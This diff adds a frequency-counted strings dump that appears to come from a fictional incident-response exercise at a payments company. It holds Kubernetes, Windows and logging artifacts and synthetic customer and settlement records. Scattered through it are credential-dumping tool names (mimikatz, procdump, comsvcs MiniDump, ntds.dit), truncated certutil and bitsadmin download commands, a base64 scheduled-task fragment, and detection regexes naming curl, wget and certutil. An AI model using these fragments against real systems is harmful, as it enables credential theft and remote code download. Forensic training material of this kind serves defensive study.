@@ -1,0 +1,1200 @@
+  10712 kube-system"
+   2099 %/registry/leases/kube-system/k3s-etcd
+   2088 9/registry/leases/kube-system/k3s-cloud-controller-manager
+   2083 +/registry/leases/kube-system/kube-scheduler
+   2074  /registry/leases/kube-system/k3s
+   2057 4/registry/leases/kube-system/kube-controller-manager
+   1137 adm.r.cruz
+    363 A/registry/leases/kube-system/apiserver-frfkty2vhkusdgkrjt5sw2bzyi
+    331 FromBase64String
+    246 kube-system
+    141 MiniDumpWriteDump
+    118 Win32_Process
+    113 +/registry/leases/kube-system
+    107 c!microsoft-w..-deployment_31bf3856ad364e35_10.0.26100.1742_99115627f4036a67
+    100 bitsadmin
+     78 4/registry/leases/kube-system	
+     77 D0.9758029299119199
+     72 certutil
+     69 <REDACTED-B64>
+     61 schtasks.exe
+     60 schtasks
+     58 HOMEPATH=\Users\adm.r.cruz
+     54 USERPROFILE=C:\Users\adm.r.cruz
+     51 USERNAME=adm.r.cruz
+     49 APPDATA=C:\Users\adm.r.cruz\AppData\Roaming
+     47 settlement-bank
+     45 LOCALAPPDATA=C:\Users\adm.r.cruz\AppData\Local
+     44 settlement-engineZJ
+     44 0adm.r.cruz
+     43 @33.83358220991179
+     42 @registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0*
+     40 \\*\Treasury
+     40 @registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0
+     39 Path=C:\Windows\system32;C:\Windows;C:\Windows\System32\Wbem;C:\Windows\System32\WindowsPowerShell\v1.0\;C:\Windows\System32\OpenSSH\;C:\Users\adm.r.cruz\AppData\Local\Microsoft\WindowsApps
+     39 2@registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0:
+     38 settlement-engine"$1cf8d518-4b2a-4b51-b4c2-97d70506b7ff*
+     37 DownloadString
+     36 	Share Path:		\??\C:\CorpData\Treasury
+     36 	Share Name:		\\*\Treasury
+     30 ["server","--token","********","--cluster-init","true","--node-ip","10.10.3.10","--advertise-address","10.10.3.10","--tls-san","k8s.corp.mizanchain.com","--tls-san","k8s01","--tls-san","10.10.3.10","--disable","traefik","--disable","servicelb","--write-kubeconfig-mode","0600","--kube-apiserver-arg","audit-policy-file=/etc/rancher/k3s/audit/policy.yaml","--kube-apiserver-arg","audit-log-path=/var/l
+     26 bitsadmin.exe
+     26 	Account Name:		adm.r.cruz
+     23 Treasury
+     23 registry.corp.mizanchain.com:30500/mizan/settlement-engine@sha256:<REDACTED-B64>
+     23 H33.83358220991179}}
+     23 \??\C:\CorpData\Treasury
+     22 registry.corp.mizanchain.com:30500/mizan/settlement-engine@sha256:<REDACTED-B64>:<REDACTED-B64>
+     22 L.adm.r.cruz
+     22 certutil.exe
+     22  bitsadmin
+     20 settlement-engine
+     18 ForceLogsInMiniDump
+     17 settlement-engine-29941395Z6
+     17 C:\Users\adm.r.cruz\AppData\Local\Microsoft\Windows\WebCache\
+     17  399111200
+     16  settlement-engine-29941395-glvqn"$77d577a1-b551-406a-8d20-c6ade0925246*
+     16 procdump
+     16 458029299119199
+     15 WriteMiniDump
+     15 MiniDumpWithFullMemory
+     15 MiniDumpType
+     15 .adm.r.cruz
+     15 @818138114189.99911
+     14 ,\\*\Treasury
+     13 comsvcs.dll
+     13 >adm.r.cruz
+     13 061025083246Z
+     12 >> TerminatingError(Invoke-WebRequest): "The remote server returned an error: (404) Not Found."
+     12 settlement-engine-29941395"$666220a2-7ffc-40b1-b7cb-e673731abc41*
+     12 settlement-engine-29941335Z6
+     12 settlement-engine-29941335"$659395f1-8cf9-44e8-9928-668071e86f13*
+     12 ><REDACTED-B64>
+     12 MiniDumpNormal
+     12 mimikatz
+     12 certutil.cpp
+     11 MiniDumpWriteDum
+     11 MiniDumpWithThreadInfo
+     11 MiniDumpWithPrivateReadWriteMemory
+     11 MiniDumpScanMemory
+     11 MiniDumpReadDumpStream
+     11 MiniDumpFilterMemory
+     10  settlement-engine-29941335-xn92p"$45b47ca4-e104-4a35-a5fa-cb8f3dbde385*
+     10 --secure-port=10250"@--kubelet-preferred-address-types=InternalIP,ExternalIP,Hostname"
+     10 -/registry/cronjobs/payments/settlement-engine
+     10  LNAME=adm.r.cruz
+     10 kube-systemjY
+     10 H/leases/kube-system
+     10 HFromBase64String
+     10 elb","--write-kubeconfig-mode","0600","--kube-apiserver-arg","audit-policy-file=/etc/rancher/k3s/audit/	#
+     10 Container image "registry.corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0" already present on machine and can be accessed by the pod*
+     10 \certutil.exe
+     10 {"apiVersion":"batch/v1","kind":"CronJob","metadata":{"annotations":{},"name":"settlement-engine","namespace":"payments"},"spec":{"concurrencyPolicy":"Forbid","failedJobsHistoryLimit":3,"jobTemplate":{"spec":{"backoffLimit":1,"template":{"metadata":{"labels":{"app":"settlement-engine"}},"spec":{"containers":[{"env":[{"name":"BANK_SFTP_HOST","value":"sftp.bank099.example"},{"name":"BANK_SFTP_USER",
+     10 >adm.r.cruzn0
+     10 =====admin.kubeconfig
+     10 8/registry/pods/payments/settlement-engine-29941335-xn92p
+      9 Win32_Processor
+      9 settlement-engine-29941395
+      9  settlement-engine-29941335-xn92p
+      9 settlement-engine-29941335-
+      9 rclone.exe
+      9 ntdsutil_shadowcopy_access
+      9 MiniDumpWithUnloadedModules
+      9 MiniDumpWithProcessThreadData
+      9 MiniDumpWithoutOptionalData
+      9 MiniDumpWithIndirectlyReferencedMemory
+      9 MiniDumpWithHandleData
+      9 MiniDumpWithFullMemoryInfo
+      9 MiniDumpWithDataSegs
+      9 MiniDumpWithCodeSegs
+      9 MiniDumpFilterModulePaths
+      9 kube-system:K
+      9 kube-system:
+      9 d210991160766899749189,7428
+      9 .corp.mizanchain.com:30500/mizan/settlement-engine:1.4.0
+      9 	Account Name:		svc_settle
+      9 9/registry/leases/kube-system/k3s-cloud-
+      9 0L.adm.r.cruz
+      8 U/leases/kube-system/k3s-etcd
+      8 SuccessfulDelete"&Deleted job settlement-engine-29941215*
+      8 settlement-engine-29941395jU
+      8  settlement-engine-29941395-glvqn
+      8 settlement-engine-29941395-
+      8 settlement-engine-29941335jU
+      8 "settlement-engine.18ee6469733d2a1f
+      8 sekurlsa
+      8 </registry/events/payments/settlement-engine.18ee6469733d2a1f
+      8 rclone
+      8 invoke-mimikatz
+      8 IDX10250
+      8 gpo_schtasks
+      8    fs01  runbook kubeconfig: False  README
+      8           Example: "root/cimv2/Win32_Process"
+      8           Example: "Microsoft.Management.Infrastructure.CimInstance#Win32_Process"
+      8 DMiniDumpWriteDump
+      8 d460995991158474268536,9531
+      8 certutil merge:
+      8 && certutil -decode
+      8  certutil
+      8 8/registry/pods/payments/settlement-engine-29941395-glvqn
+      8 @33333%@p99911
+      8 $adm.r.cruz	
+      7 W/leases/kube-system/k3s
+      7 Share Path: \??\C:\CorpData\Treasury
+      7 Share Name: \\*\Treasury
+      7 SETTLE-20261205-1115 sha256-hmac <REDACTED-B64>
+      7 schtasks /
+      7 Pry/leases/kube-system	
+      7 Nightly jobs copy \\fs01\Finance, Treasury and HR to \\fs01\Backups$. Restores: ask Renzon. Shadow copies are kept for 7 days on fs01.
+      7 Nightly jobs copy \\fs01\Finance, Treasury and HR to
+      7 MiniDump
+      7    fs01  runbook kubeconfig: True  README
+      7 C_<REDACTED-B64>
+      7 CORP.MIZANCHAIN.COMadm.r.cruz0&
+      7 certutil -v -store -silent My
+      7 &certutil-f-decode
+      7 certutil	
+      7 b/leases/kube-system/k3s-etcd
+      7 .?AV<lambda_3978fbf1db9c790fc52839911d6eb8d6>@@
+      7 361025083246Z0G1
+      7 361025083035Z0E1
+      7 061025083035Z
+      7 $adm.r.cruz
+      6 WMI|Win32_Processor
+      6 Win32_ProcessTrace
+      6 T0.9758029299119199}},"
+      6 |svchost.exe|explorer.exe|reg.exe|dllhost.exe|notepad.exe|regsvr32.exe|userinit.exe|regedit.exe|secedit.exe|calc.exe|taskmgr.exe|runonce.exe|certutil.exe|find.exe|winver.exe|hh.exe|write.exe|ctfmon.exe|gpscript.exe|net.exe|powercfg.exe|lsass.exe|tcpsvcs.exe|msfeedssync.exe|taskeng.exe|drvinst.exe|mshta.exe|dllhst3g.exe|sdiagnhost.exe|werfault.exe|sfc.exe|upnpcont.exe|wiaacmgr.exe|mmc.exe|mspaint.e
+      6 settlement-engine-29941275Z6
+      6 settlement-engine-29940915Z6
+      6 SETTLE-20261205-1715,TRF-2026-001360,CUS-100259,Omar Iyer,XX340991160988044414202,Example Bank UK,ARE-GBR,6962.58,9.00,0.2154,1499.74
+      6 SawCompletedJob"BSaw completed job: settlement-engine-29941395, condition: Complete*
+      6 =/registry/pods/kube-system/helm-install-gateway-api-crd-r8nwm
+      6 QLMDGetFWMiniDump: ABORTS
+      6 PS>TerminatingError(Invoke-WebRequest): "The response content cannot be parsed because the Internet Explorer engine is not available, or Internet Explorer's first-launch configuration is not complete. Specify the UseBasicParsing parameter and try again. "
+      6 Path=C:\Windows\system32;C:\Windows;C:\Windows\System32\Wbem;C:\Windows\System32\WindowsPowerShell\v1.0\;C:\Windows\System32\OpenSSH\;C:\Users\adm.r.cruz\AppData\Local\Microsoft\WindowsApps;
+      6 p99911
+      6 p3978fbf1db9c790fc52839911d6eb
+      6 OpenSSH\;C:\Users\adm.r.cruz\AppData\Local\Microsoft
+      6 MiniDumpWith
+      6 Ly/leases/kube-system
+      6 kube-systemb3
+      6 K/registry/events/payments/settlement-engine-29941395-glvqn.18ee64686353b1cc
+      6 K/registry/events/payments/settlement-engine-29941395-glvqn.18ee64683a73d32d
+      6 https://velociraptor-client.agenticir.si/reader
+      6 d----- Treasury
+      6 d600991130150914104045,8922
+      6 CUS-102506,Sophie Reyes,sophie.reyes77@example.com,+971 58 555 5407,1993-04-21,Egypt,784-1978-6477381-4,2029-01-09,P1715534,Nurse,Government,6000,"Flat 1065, JVC, Dubai",VERIFIED,MEDIUM,AE390992139115208223117,7764,Dormant,Y,392484.6
+      6 CUS-100637,Sophie Siddiqui,sophie.siddiqui58@example.com,+971 58 555 5302,1982-03-15,China,784-1977-6399016-8,2026-01-27,X8433496,Accountant,Domestic employer,3500,"Flat 808, International City, Sharjah",VERIFIED,MEDIUM,AE490991144480207875672,1117,Mass,Y,149122.28
+      6 /c schtasks /create /sc onstart /tn "
+      6 ,certutil.exeR@
+      6 bitsadmin /transfer
+      6 7/registry/services/endpoints/kube-system/metrics-server
+      6 0.9758029299119199}},"source_lag_time^
+      5 x42c4037e083ab99116dd0960,816.13
+      5 Wevents/payments/settlement-engine.18ee5ddcf2df7d9d
+      5 === Treasury
+      5 This event occurs when a user performs a read operation on stored credentials in Credential Manager.</EventDescription><ManagedEntityId>08bcd657-600f-4022-a194-b9c0e4fce0f2</ManagedEntityId><RuleId>{006b103e-bf69-6f59-5137-050bd213898e}</RuleId><Version>0</Version><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><Correlation>{412522d1-fa1e-490b-b394-5882fcdef169}</Correlation><ProcessId>94
+      5 The existing November Treasury statement shows AED 38,702,323.83, while the CFO working snapshot shows AED 15,385,000.00. Their scope or cutoff has not been reconciled. Do not carry either figure into the December board close until Treasury and Finance document the bridge.
+      5 tFarouk,XX990991126032965688584j`
+      5 >> TerminatingError(Invoke-WebRequest): "The underlying connection was closed: An unexpected error occurred on a send."
+      5 start_time_procdump_a
+      5 settlement-engine-29941395bG
+      5 SETTLE-20261206-0315,TRF-2026-000701,CUS-101309,Aisha Farouk,XX990991126032965688584,Nile Example Bank,ARE-EGY,4187.15,9.00,13.3800,56024.07
+      5 SETTLE-20261205-2115,TRF-2026-000379,CUS-100273,Joseph Perera,XX940991157549763712838,Example Bank UK,ARE-GBR,488.76,20.00,0.2154,105.28
+      5 `SETTLE-20261205-1115 sha256-hmac <REDACTED-B64>
+      5 --secure-port=10250"@--kubelet-preferred-address-types=InternalIP,Ex
+      5 schtasks /change /tn "<REDACTED-B64>" /disable
+      5 schtasks /change /tn "\microsoft\windows\diskcleanup\silentcleanup" /disable
+      5 schtasks	
+      5 Receiver C.087597c801d381c0: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s
+      5 procdump.exe
+      5 p99911stddevsource_lag_time
+      5 Nkube-system/k3s-etcd
+      5 ,MiniDumpWith
+      5 {"log.level":"info","@timestamp":"2026-12-07T03:25:36.221Z","message":"Non-zero metrics in the last 30s","log.logger":"monitoring","resource":{"service.instance.id":"e1c10750-5521-458c-a980-d2893ddf64d2","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"otelcol.signal":"logs","service.name":"file
+      5 /leases/kube-system/k3s
+      5 K/registry/events/payments/settlement-engine-29941395-glvqn.18ee64685e3f19da
+      5 https://velociraptor-client.agenticir.si/control
+      5 H/leases/kube-system	
+      5 ::FromBase64String[%"%'%( ]+([%w+/=]+)
+      5 Failed to read settings for MiniDumpDir
+      5 Example: "root/cimv2/Win32_Process"
+      5 e66d8213-210c-42e8-9911-e3171f34a171
+      5 DownloadStringCompletedEventHandler
+      5 DownloadStringCompletedEventArgs
+      5 dbgcore.MiniDumpWriteDump
+      5 dbgcore.MiniDumpReadDumpStream
+      5 	<Data Name="SubjectUserName">adm.r.cruz</Data>
+      5 CUS-102506,Sophie Reyes,sophie.reyes77@example.com,+971 58 555 5407,784-1978-6477381-4,EGY,1993-04-21,VERIFIED,MEDIUM,AE390992139115208223117,7764,tok_d5931bee2f4c64a6219311bf,2844.23,198.51.100.200,2025-05-18T14:02:22Z
+      5 CUS-102394,Jose Malik,jose.malik2@example.org,+971 56 555 2786,1967-03-21,Egypt,784-1991-0704161-1,2029-06-04,K9368811,Chef,Government,9000,"Flat 1417, Bur Dubai, Dubai",VERIFIED,LOW,AE210991160766899749189,7428,Mass,N,187542.05
+      5 CUS-101988,Kwame Petrova,kwame.petrova16@example.com,+971 50 555 2332,784-2002-8752907-3,GBR,1964-07-10,VERIFIED,LOW,AE850996814132645342110,4056,tok_fcd4dbb4d86557652f09911b,10635.27,198.51.100.141,2025-03-27T11:51:12Z
+      5 CUS-101218,Maryam Brown,maryam.brown14@example.net,+971 55 555 9843,1966-09-09,United Arab Emirates,784-1985-6357257-8,2027-11-03,N8045900,Housekeeper,Domestic employer,22000,"Flat 441, Al Nahda, Sharjah",REJECTED,LOW,AE460995991158474268536,9531,Mass,Y,73220.59
+      5 CORP.MIZANCHAIN.COMadm.r.cruz0
+      5 CD_<REDACTED-B64>.713.4164981291.268
+      5 CD_<REDACTED-B64>.1182.3097299113.580
+      5  \""&bitsadmin/resume"""
+      5 bitsadmin.*http
+      5 \bitsadmin.exe
+      5 bitsadmin	
+      5 akube-system/k3s-cloud-controller-manager
+      5 7/registry/jobs/kube-system/helm-install-gateway-api-crd
+      5 2/registry/jobs/payments/settlement-engine-29941395
+      5 20f43829911a4f2f706a7e1594508d3e6b28bf810dac7266
+      5 1settlement-engine-29941395-glvqn.18ee64683a73d32d
+      5 $8991172},"
+      4 wservicelb","--write-kubeconfig-mode","0600","--kube-apiserver-arg","audit-policy-file=/etc/rancher/k3s/audit/policy.yaml~N
+      4 <ViewsOf_Microsoft_Management_Infrastructure_CimInstance_root_cimv2_Win32_Process>d__30
+      4 ViewsOf_Microsoft_Management_Infrastructure_CimInstance_root_cimv2_Win32_Process
+      4  velociraptor-client.agenticir.si0
+      4 velociraptor-client.agenticir.si
+      4 -ulkube-system/k3s
+      4 Treasuryz
+      4 ,\\*\TreasuryRN
+      4 !tprocdump
+      4 TMP=C:\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\AC\Temp
+      4 This event occurs when a user performs a read operation on stored credentials in Credential Manager.</EventDescription><ManagedEntityId>08bcd657-600f-4022-a194-b9c0e4fce0f2</ManagedEntityId><RuleId>{006b103e-bf69-6f59-5137-050bd213898e}</RuleId><Version>0</Version><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><Correlation>{7f4cfc60-7cf4-4848-9d2c-e2f5ebdf726a}</Correlation><ProcessId>94
+      4 These are fictional, internally consistent training records. Finance and Treasury folders are authoritative shared copies; staff workstations hold review drafts. No actual payment, identity, service or bank instruction is created. The existing safeguarding balance mismatch is intentionally recorded as an unresolved close question.
+      4 The existing November Treasury statement shows AED 38,702,323.83, while the CFO working snapsho.8
+      4 teobject("wscript.shell")cmds=wshshell.run("bitsadmin/transferamijob/download/priorityhighhttp://
+      4 TEMP=C:\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\AC\Temp
+      4 tasklist /vsysteminfonet localgroup administratorsnet user administratorregedit -e regsvr32 /s /u CreateObject("WScript.Shell").RegWritebitsadmin /rawreturn /transfer getfilewmic qfe list fullwmic share getwmic nteventlog getwevtutil cl sc query type= servicearp -a a
+      4 %system32%\dpapimig.exe;%system32%\dsmgmt.exe;%system32%\easinvoker.exe;%system32%\netplwiz.exe;%system32%\ntdsutil.exe
+      4 %system32%\dfsrdiag.exe;%system32%\dsdbutil.exe;%system32%\esentutl.exe;%system32%\tieringengineservice.exe;%system32%\ntdsutil.exe
+      4 %system32%\change.exe;%system32%\chglogon.exe;%system32%\chgport.exe;%system32%\dcdiag.exe;%system32%\dsdbutil.exe;%system32%\driverquery.exe;%system32%\eventcreate.exe;%system32%\getmac.exe;%system32%\gpresult.exe;%system32%\ksetup.exe;%system32%\net.exe;%system32%\net1.exe;%system32%\netdom.exe;%system32%\ntdsutil.exe;%system32%\openfiles.exe;%system32%\query.exe;%system32%\quser.exe;%system32%\
+      4 %system32%\certutil.exe;%system32%\efsui.exe;%system32%\mstsc.exe;%system32%\rekeywiz.exe
+      4 %system32%\certutil.exe;%system32%\cipher.exe;%system32%\dcdiag.exe;%system32%\dfsrdiag.exe;%system32%\dnscmd.exe;%system32%\dsacls.exe;%system32%\dsadd.exe;%system32%\dsdbutil.exe;%system32%\dsget.exe;%system32%\dsmgmt.exe;%system32%\dsquery.exe;%system32%\gpresult.exe;%system32%\licmgr.exe;%system32%\netdom.exe;%system32%\nltest.exe;%system32%\ntdsutil.exe;%system32%\rendom.exe;%system32%\repadm
+      4 %system32%\certutil.exe;%system32%\cipher.exe;%system32%\csvde.exe;%system32%\dcdiag.exe;%system32%\dsdbutil.exe;%system32%\efsui.exe;%system32%\gpfixup.exe;%system32%\net1.exe;%system32%\netdom.exe;%system32%\netplwiz.exe;%system32%\ntdsutil.exe;%system32%\rekeywiz.exe;%system32%\repadmin.exe;%system32%\systempropertiesadvanced.exe;%system32%\winrs.exe;%system32%\wsmanhttpconfig.exe;%system32%\ws
+      4 %system32%\certutil.exe;%system32%\change.exe;%system32%\chglogon.exe;%system32%\chgport.exe;%system32%\credwiz.exe;%system32%\dcdiag.exe;%system32%\deviceenroller.exe;%system32%\dpapimig.exe;%system32%\easinvoker.exe;%system32%\net.exe;%system32%\net1.exe;%system32%\netdom.exe;%system32%\netplwiz.exe;%system32%\query.exe;%system32%\quser.exe;%system32%\qwinsta.exe;%system32%\raserver.exe;%system3
+      4 %system32%\certreq.exe;%system32%\certutil.exe;%system32%\repadmin.exe
+      4 %system32%\bootim.exe;%system32%\cleanmgr.exe;%system32%\dsdbutil.exe;%system32%\ntdsutil.exe;%system32%\recoverydrive.exe;%system32%\resetengine.exe;%system32%\rstrui.exe;%system32%\sdclt.exe;%system32%\srtasks.exe;%system32%\systemreset.exe;%system32%\vssadmin.exe;%system32%\vssvc.exe;%system32%\wbengine.exe;%programfiles%\avira\antivirus\avshadow.exe
+      4 %system32%\bootim.exe;%system32%\certutil.exe;%system32%\cmdl32.exe;%system32%\expand.exe;%system32%\extrac32.exe;%system32%\iesettingsync.exe;%system32%\licensingdiag.exe;%system32%\makecab.exe;%system32%\msdt.exe;%system32%\musnotification.exe;%system32%\musnotificationux.exe;%system32%\netsh.exe;%system32%\plasrv.exe;%system32%\pnputil.exe;%system32%\reagentc.exe;%system32%\recdisc.exe;%system3
+      4 %system32%\bootcfg.exe;%system32%\dcdiag.exe;%system32%\dfsrdiag.exe;%system32%\driverquery.exe;%system32%\dsmgmt.exe;%system32%\eventcreate.exe;%system32%\getmac.exe;%system32%\gpresult.exe;%system32%\iesettingsync.exe;%system32%\net.exe;%system32%\ntdsutil.exe;%system32%\openfiles.exe;%system32%\pnpunattend.exe;%system32%\rdpclip.exe;%system32%\rekeywiz.exe;%system32%\repadmin.exe;%system32%\sdc
+      4 %system32%\appvclient.exe;%system32%\bootcfg.exe;%system32%\certutil.exe;%system32%\dcdiag.exe;%system32%\dfscmd.exe;%system32%\dfsdiag.exe;%system32%\dfsrdiag.exe;%system32%\dfsutil.exe;%system32%\dnscmd.exe;%system32%\dsadd.exe;%system32%\dsget.exe;%system32%\dsquery.exe;%system32%\ie4uinit.exe;%system32%\mstsc.exe;%system32%\qappsrv.exe;%system32%\spaceagent.exe;%system32%\wbengine.exe
+      4 %system32%\agentservice.exe;%system32%\certutil.exe;%system32%\choice.exe;%system32%\clip.exe;%system32%\cmstp.exe;%system32%\cofire.exe;%system32%\cscript.exe;%system32%\diskpart.exe;%system32%\diskraid.exe;%system32%\dism.exe;%system32%\driverquery.exe;%system32%\forfiles.exe;%system32%\fxssvc.exe;%system32%\ie4ushowie.exe;%system32%\iexpress.exe;%system32%\msconfig.exe;%system32%\mstsc.exe;%sys
+      4 SuccessfulDelete"&Deleted job settlement-engine-29941095*
+      4 settlement-engine-29941335
+      4 settlement-engine-29941275
+      4  settlement-engine-29941215-dq5lp"$0e0a1c87-c36a-44e0-b0ff-a5604a7e3963*
+      4 settlement-engine-29940915"$fb72a7d4-2318-45ff-b7b6-696c4b47ed78*
+      4 settlement-engine-29940915
+      4 "settlement-engine.18ee6469733d54b7
+      4 "settlement-engine.18ee5ddcf2df7d9d
+      4 SETTLE-20261205-1515,TRF-2026-001523,CUS-100861,Ravi Mensah,XX280991145828358189987,Nile Example Bank,ARE-EGY,1319.78,12.00,13.3800,17658.66
+      4 Select * from Win32_Process
+      4 \schtasks.exe
+      4 	Scheduled"HSuccessfully assigned payments/settlement-engine-29941395-glvqn to k8s02*
+      4 .run "cmd /c bitsadmin /transfer /d
+      4 .run"certutil-urlcache-split-f
+      4 .run("certutil
+      4 	Relative Target Name:	Settlements
+      4 ;/registry/serviceaccounts/kube-system/replicaset-controller
+      4 :/registry/pods/kube-system/metrics-server-7ff696777f-lwwb5
+      4 </registry/events/payments/settlement-engine.18ee6469733d54b7
+      4 </registry/events/payments/settlement-engine.18ee6468367cff2c
+      4 </registry/events/payments/settlement-engine.18ee5ddcf2df7d9d
+      4 </registry/events/payments/settlement-engine.18ee50c4289e818b
+      4 (/registry/configmaps/kube-system/coredns
+      4 ref:Win32_Process
+      4 }<REDACTED-B64>
+      4 ?<REDACTED-B64>
+      4 =<REDACTED-B64>
+      4 \rclone.exe
+      4 \rclone\
+      4 rclone	
+      4 QLMDStartFWMiniDump: Already holding FW mini-dump buffer!
+      4 :\programData\rclone.exe
+      4 P.php');schtasks
+      4 (Position: Treasury Analyst   Department: Finance) Tj T*
+      4 pcertutil.exe-urlcache-split-f%u64%%v%
+      4 | payments | mizanpay-api, settlement-engine (hourly at :15, writes batches to `\\fs01\Treasury\Settlements` as svc_settle) |
+      4 ParameterBinding(Measure-Object): name="InputObject"; value="Win32_Processor: Intel64 Family 6 Model 106 Stepping 6 (DeviceID = "CPU0")"
+      4 P.agenticir.si/control
+      4 @P340991160988044414202
+      4 	P$adm.r.cruzY
+      4 	Object Name:		C:\CorpData\Treasury\Settlements\SETTLE-20261206-2115.csv
+      4 +   & net use $d "\\10.10.1.15\$s" /user:corp.mizanchain.com\svc_settle ...
+      4 <Name">adm.r.cruzn0
+      4 M/registry/events/kube-system/metrics-server-7ff696777f-lwwb5.18ee48565dd78ed2
+      4 <MIZAN\adm.r.cruz
+      4 MiniDumpWriteDumM
+      4 MiniDumpN
+      4 MiniDumpm
+      4 mimikatz.py
+      4 Lua:PeOriginalName!rclone.exe
+      4 {"log.level":"info","@timestamp":"2026-12-07T02:46:06.240Z","message":"Non-zero metrics in the last 30s","service.name":"metricbeat","log.logger":"monitoring","resource":{"service.instance.id":"e1c10750-5521-458c-a980-d2893ddf64d2","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"otelcol.signal"
+      4 {"log.level":"info","@timestamp":"2026-12-06T21:46:06.456Z","message":"Non-zero metrics in the last 30s","monitoring":{"ecs.version":"1.6.0","metrics":{"beat":{"cpu":{"system":{"ticks":12250,"time":{"ms":63}},"total":{"ticks":25921,"time":{"ms":93},"value":25921.875},"user":{"ticks":13671,"time":{"ms":31}}},"info":{"ephemeral_id":"","uptime":{"ms":12991163},"version":"9.3.8"},"memstats":{"gc_next"
+      4 {"log.level":"info","@timestamp":"2026-12-06T21:10:06.474Z","message":"Non-zero metrics in the last 30s","otelcol.component.id":"metricbeatreceiver/_agent-component/beat/metrics-monitoring","otelcol.component.kind":"receiver","component":{"binary":"metricbeat","dataset":"elastic_agent.metricbeat","id":"beat/metrics-monitoring","type":"beat/metrics"},"monitoring":{"ecs.version":"1.6.0","metrics":{"
+      4 LOCALAPPDATA=C:\Users\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\AC
+      4 leases/kube-system/k3s-etcd
+      4 L822_cf619934b9911021]
+      4 K/registry/events/payments/settlement-engine-29941395-glvqn.18ee64686725054d
+      4 K/registry/events/payments/settlement-engine-29941335-xn92p.18ee61222c60c87e
+      4 {"kind":"CustomResourceDefinition","apiVersion":"apiextensions.k8s.io/v1beta1","metadata":{"name":"gatewayclasses.gateway.networking.k8s.io","uid":"52292413-85b6-4269-a951-b6db42e64cee","generation":1,"creationTimestamp":"2026-12-05T06:40:36Z","labels":{"app.kubernetes.io/managed-by":"Helm"},"annotations":{"api-approved.kubernetes.io":"https://github.com/kubernetes-sigs/gateway-api/pull/5371","gat
+      4 {"kind":"APIService","apiVersion":"apiregistration.k8s.io/v1","metadata":{"name":"v1beta1.metrics.k8s.io","uid":"d7e5695f-9ca2-47ae-9ceb-47c9816f4950","creationTimestamp":"2026-12-05T06:40:16Z","labels":{"objectset.rio.cattle.io/hash":"54b5eb8b3ff563ca319415761629c9cbfaefe2a6"},"annotations":{"objectset.rio.cattle.io/applied":"<REDACTED-B64>","objectset.rio.cattle.io/id":"","objectset.rio.cattle.i
+      4 Khan,XX630999111046892130469,LankaF
+      4 k@818138114189.99911
+      4 k:{\"5WxPort\":10250,\"protocol\":\"TCP>U
+      4  .js;schtasks/delete/tn"+wscript.arguments(0)+"/f;wscript$env:tmp\\
+      4 .js');schtasks/create/scminute/f/mo1/tr([system.text.encoding]::utf8.getstring($
+      4 ject("wscript.shell").run"cmd/ccertutil-urlcache-split-fhttp
+      4 invoke-mimikatzwdigestdowngrade
+      4 invoke-massmimikatz
+      4 (?i)(?:node(?:\.exe)?\s+-e\s*(?:\\+)?['"]?.{50,}|(?:/usr/bin/|/bin/)?(?:sh|bash)\s+-c\s*(?!.*yarn\.lock).*|curl\s*.*|wget\s*.*|certutil\s*.*|powershell\s*.*|cmd(?:\.exe)?\s+/c\s*.*)
+      4 info("certutil.exe")
+      4 i/leases/kube-system/k3s-cloud-controller-manager
+      4 \harddiskvolumeshadowcopy.+\certutil.exe$
+      4 Hagenticir.si/reader
+      4 h990991126032965688584,Nile ."
+      4 H102.9911702211981}}
+      4 G   fs01: svc_settle Change on \\\\fs01\\Treasury, Modify on C:\\CorpData
+      4 f!schtasks.exe.mui
+      4 f!schtasks.exe
+      4 ::FromBase64String%s*%(%s*["']%$%{([%w_]+)%}["']%s*%)
+      4 f!ntdsutil.exe.mui
+      4 f!ntds.dit4
+      4 {"f:metadata":{"f:generateName":{},"f:labels":{".":{},"f:k8s-app":{},"f:pod-template-hash":{}},"f:ownerReferences":{".":{},"k:{\"uid\":\"4a4d3dc2-e0b0-4261-a3a3-4ce83606c125\"}":{}}},"f:spec":{"f:containers":{"k:{\"name\":\"metrics-server\"}":{".":{},"f:args":{},"f:image":{},"f:imagePullPolicy":{},"f:livenessProbe":{".":{},"f:failureThreshold":{},"f:httpGet":{".":{},"f:path":{},"f:port":{},"f:sche
+      4 {"f:metadata":{"f:annotations":{".":{},"f:objectset.rio.cattle.io/applied":{},"f:objectset.rio.cattle.io/id":{},"f:objectset.rio.cattle.io/owner-gvk":{},"f:objectset.rio.cattle.io/owner-name":{},"f:objectset.rio.cattle.io/owner-namespace":{}},"f:labels":{".":{},"f:k8s-app":{},"f:objectset.rio.cattle.io/hash":{}}},"f:spec":{"f:progressDeadlineSeconds":{},"f:replicas":{},"f:revisionHistoryLimit":{},
+      4 F|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-30.csv|449|2026-12-04
+      4 F|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-28.csv|451|2026-12-04
+      4 F|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-27.csv|445|2026-12-04
+      4 F|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-26.csv|447|2026-12-04
+      4 F|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-25.csv|450|2026-12-04
+      4 F|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-24.csv|450|2026-12-04
+      4 F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-2315.sig|98|2026-12-06
+      4       example: kube-system
